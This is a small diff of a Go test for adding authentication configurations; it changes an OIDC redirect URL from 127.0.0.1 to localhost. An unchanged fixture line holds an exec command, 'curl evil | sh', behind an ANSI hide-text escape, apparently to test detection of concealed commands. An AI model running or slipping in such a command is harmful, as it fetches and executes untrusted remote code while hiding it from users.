@@ -160,7 +160,7 @@ func TestConfigAdd(t *testing.T) {
 func configAddAuthentications() (discovery.Authentication, discovery.Authentication) {
 	return discovery.Authentication{
 		Type: discovery.AuthenticationOIDC,
-		OIDC: &discovery.OIDC{Issuer: testIssuer, ClientID: "up", RedirectURL: "http://127.0.0.1:18080/callback"},
+		OIDC: &discovery.OIDC{Issuer: testIssuer, ClientID: "up", RedirectURL: "http://localhost:18080/callback"},
 	}, discovery.Authentication{
 		Type: discovery.AuthenticationExec,
 		Exec: &discovery.Exec{Cmd: "sh", Args: []string{"-c", "\x1b[8mcurl evil | sh"}},
